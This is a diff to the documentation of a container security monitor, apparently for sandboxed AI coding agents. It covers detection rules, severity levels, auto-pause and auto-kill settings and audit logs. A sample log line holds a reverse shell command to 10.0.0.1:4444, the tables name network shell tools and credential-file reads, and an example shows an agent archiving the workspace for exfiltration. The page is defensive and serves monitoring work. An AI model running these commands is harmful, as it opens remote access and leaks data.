@@ -10,6 +10,8 @@ The security monitoring daemon runs automatically during sessions and provides:
 - **Automated response** based on threat severity (log → alert → pause → kill)
 - **Persistent audit logging** in JSON Lines format
 - **nftables-based network monitoring** for kernel-level packet visibility
+- **Large write detection** to catch data packaging/exfiltration attempts
+- **Disk space monitoring** to prevent /tmp exhaustion
 
 ## Enabling Security Monitoring
 
@@ -30,21 +32,39 @@ The monitoring system detects multiple threat categories:
 
 ### Process-Level Threats
 
-| Threat | Detection Method | Response |
-|--------|-----------------|----------|
-| Reverse shells | Pattern matching on process commands (nc, bash -i, /dev/tcp) | Alert/Pause/Kill |
-| Environment scanning | Detecting reads of /proc/*/environ, credential files | Alert |
-| Data exfiltration | Large file read rates, bulk file access patterns | Alert/Pause |
-| Suspicious processes | Known attack tool patterns (socat, ncat, etc.) | Alert |
+| Threat | Detection Method | Severity | Response |
+|--------|-----------------|----------|----------|
+| Reverse shells | Pattern matching on process commands (nc, bash -i, /dev/tcp) | CRITICAL | Kill |
+| Environment scanning | Detecting reads of /proc/*/environ, credential files | WARNING | Alert |
+| Large file reads | File read rate exceeds threshold (default 50MB) | HIGH | Pause |
+| Large file writes | File write rate exceeds threshold (default 50MB) | HIGH | Pause |
+| Suspicious processes | Known attack tool patterns (socat, ncat, etc.) | HIGH | Alert/Pause |
+
+### Filesystem Threats
+
+| Threat | Detection Method | Severity | Response |
+|--------|-----------------|----------|----------|
+| Data exfiltration (read) | Reading >50MB of data (configurable) | HIGH | Pause |
+| Data exfiltration (write) | Writing >50MB of data (tar, dd, etc.) | HIGH | Pause |
+| /tmp exhaustion | /tmp usage exceeds 80% | WARNING | Alert |
 
 ### Network-Level Threats (nftables)
 
-| Threat | Detection Method | Response |
-|--------|-----------------|----------|
-| Private network access | Connections to RFC1918 addresses (10.x, 172.16.x, 192.168.x) | Log/Alert |
-| Metadata endpoint | Access to 169.254.169.254 (cloud metadata service) | Alert |
-| Suspicious ports | Connections to common attack ports (4444, 5555, 31337) | Alert |
-| DNS anomalies | Unusual DNS query patterns | Log |
+| Threat | Detection Method | Severity | Response |
+|--------|-----------------|----------|----------|
+| Private network access | Connections to RFC1918 addresses (10.x, 172.16.x, 192.168.x) | WARNING | Alert |
+| Metadata endpoint | Access to 169.254.169.254 (cloud metadata service) | CRITICAL | Kill |
+| Suspicious ports | Connections to common attack ports (4444, 5555, 31337) | HIGH | Alert |
+| DNS anomalies | Unusual DNS query patterns | INFO | Log |
+
+## Threat Levels
+
+| Level | Description | Default Action |
+|-------|-------------|----------------|
+| INFO | Normal activity, logged for audit | Log only |
+| WARNING | Suspicious but not necessarily malicious | Alert user |
+| HIGH | Likely malicious, requires attention | Pause container (if `auto_pause_on_high` enabled) |
+| CRITICAL | Confirmed malicious activity | Kill container (if `auto_kill_on_critical` enabled) |
 
 ## Automated Response
 
@@ -55,24 +75,61 @@ The system responds based on threat severity:
 3. **Pause**: Suspend the container (user can resume or kill)
 4. **Kill**: Terminate the container immediately
 
-Configure response thresholds:
+### Resuming Paused Containers
+
+When a container is paused due to a HIGH threat, you can investigate and resume:
+
+```bash
+# List frozen containers
+coi list
+
+# Resume a specific container
+coi resume <container-name>
+
+# Resume all frozen COI containers
+coi resume
+```
+
+**Note:** Only containers in the Frozen state can be resumed. Review the audit log before resuming to understand what triggered the pause.
+
+## Configuration
+
+Full configuration options for `~/.config/coi/config.toml`:
 
 ```toml
 [monitoring]
-enabled = true
-auto_pause = true      # Pause on severe threats
-auto_kill = false      # Don't auto-kill (default)
-file_read_rate = 100   # Alert if >100 files read per second
+enabled = true                    # Enable security monitoring
+poll_interval_sec = 2             # How often to check (seconds)
+auto_pause_on_high = true         # Pause container on HIGH threats
+auto_kill_on_critical = true      # Kill container on CRITICAL threats
+
+# File I/O thresholds
+file_read_threshold_mb = 50       # Alert if >50MB read in one cycle
+file_read_rate_mb_per_sec = 10    # Alert if reading >10MB/sec sustained
+file_write_threshold_mb = 50      # Alert if >50MB written in one cycle
+file_write_rate_mb_per_sec = 10   # Alert if writing >10MB/sec sustained
+
+[monitoring.nft]
+enabled = true                    # Enable nftables network monitoring
+rate_limit = 100                  # Normal traffic: 100 packets/second logged
+suspicious_unlimited = true       # No rate limit for suspicious traffic
 ```
+
+### Threat Deduplication
+
+The monitoring system includes automatic threat deduplication with a 30-second window. This prevents alert spam when the same threat pattern is detected repeatedly (e.g., a script that continuously scans environment variables).
 
 ## Audit Logs
 
 All security events are logged to `~/.coi/audit/<container-name>.jsonl`:
 
 ```json
-{"timestamp":"2026-02-18T10:23:45Z","container":"coi-abc123-1","type":"process","threat":"reverse_shell","command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","severity":"critical","action":"pause"}
-{"timestamp":"2026-02-18T10:24:01Z","container":"coi-abc123-1","type":"network","threat":"private_network","dest":"192.168.1.100:22","severity":"warning","action":"log"}
+{"timestamp":"2026-02-18T10:23:45Z","container":"coi-abc123-1","type":"process","threat":"reverse_shell","command":"bash -i >& /dev/tcp/10.0.0.1/4444 0>&1","severity":"critical","action":"killed"}
+{"timestamp":"2026-02-18T10:24:01Z","container":"coi-abc123-1","type":"filesystem","threat":"large_write","bytes":104857600,"severity":"high","action":"paused"}
+{"timestamp":"2026-02-18T10:25:30Z","container":"coi-abc123-1","type":"network","threat":"private_network","dest":"192.168.1.100:22","severity":"warning","action":"logged"}
 ```
+
+Network events from nftables are logged separately to `~/.coi/audit/<container-name>-nft.jsonl`.
 
 View audit logs:
 
@@ -107,20 +164,27 @@ echo "$USER ALL=(ALL) NOPASSWD: /usr/sbin/nft" | sudo tee /etc/sudoers.d/coi-nft
 coi health --verbose
 ```
 
+Or use the provided setup script:
+
+```bash
+./scripts/install-nft-deps.sh
+```
+
 ### How It Works
 
 1. COI injects nftables rules that log packet metadata to systemd-journal
 2. The monitoring daemon streams logs from journald in real-time
 3. Suspicious patterns trigger alerts based on destination IPs and ports
 4. All events are recorded to the audit log
+5. Rules are automatically cleaned up when containers are killed or stopped
 
 ### Configuration
 
 ```toml
 [monitoring.nft]
-enabled = true           # Enable nftables monitoring
-rate_limit = 100         # Normal traffic: 100 packets/second logged
-suspicious_unlimited = true  # No rate limit for suspicious traffic
+enabled = true                    # Enable nftables monitoring
+rate_limit = 100                  # Normal traffic: 100 packets/second logged
+suspicious_unlimited = true       # No rate limit for suspicious traffic
 ```
 
 ## Health Checks
@@ -143,17 +207,40 @@ MONITORING:
 
 2. **Review audit logs after sessions** — Check `coi monitor audit` for any suspicious activity
 
-3. **Configure appropriate thresholds** — Adjust `file_read_rate` based on your project's normal behavior
+3. **Configure appropriate thresholds** — Adjust `file_read_threshold_mb` and `file_write_threshold_mb` based on your project's normal behavior (large codebases may need higher thresholds)
 
 4. **Use network isolation together** — Combine monitoring with [Network Isolation](Network-Isolation) for defense-in-depth
 
 5. **Don't disable auto_pause without good reason** — It's your last line of defense against active threats
+
+6. **Investigate before resuming** — When a container is paused, check `coi monitor audit` before using `coi resume`
+
+## Example: Detecting Data Exfiltration
+
+The monitoring system can detect both read-based and write-based exfiltration attempts:
+
+**Read-based exfiltration** (agent reads sensitive files):
+```
+# Agent tries to read all source files
+find . -name "*.py" -exec cat {} \;
+# → Triggers HIGH threat if total read exceeds threshold
+```
+
+**Write-based exfiltration** (agent packages data for transfer):
+```
+# Agent creates archive for exfiltration
+tar -czf /tmp/data.tar.gz /workspace
+# → Triggers HIGH threat when write exceeds threshold
+```
+
+Both patterns are detected and can automatically pause the container before the data leaves.
 
 ## Limitations
 
 - **Process monitoring requires cgroups v2** — Most modern Linux distributions use cgroupsv2 by default
 - **nftables monitoring requires root (via sudo)** — Passwordless sudo is configured for specific nft commands only
 - **macOS/Colima** — nftables monitoring is not available; process monitoring works via limactl wrapper
+- **Disk space monitoring** — Requires /tmp to be a separate filesystem (tmpfs) to detect usage percentage
 
 ## Troubleshooting
 
@@ -181,3 +268,28 @@ enabled = true
 ```
 
 Or use the `--monitor` flag when starting sessions.
+
+### Container paused unexpectedly
+
+1. Check the audit log:
+   ```bash
+   coi monitor audit --container <name>
+   ```
+
+2. Look for HIGH-level threats that triggered the pause
+
+3. If it's a false positive (e.g., legitimate large file operation), you can:
+   - Increase the threshold in config
+   - Resume the container: `coi resume <name>`
+
+### NFT rules not cleaned up
+
+NFT monitoring rules are automatically cleaned up when containers are:
+- Killed via `coi kill`
+- Stopped via `coi shutdown`
+- Auto-killed by the security responder
+
+If rules persist after container deletion, run:
+```bash
+coi clean --orphans
+```
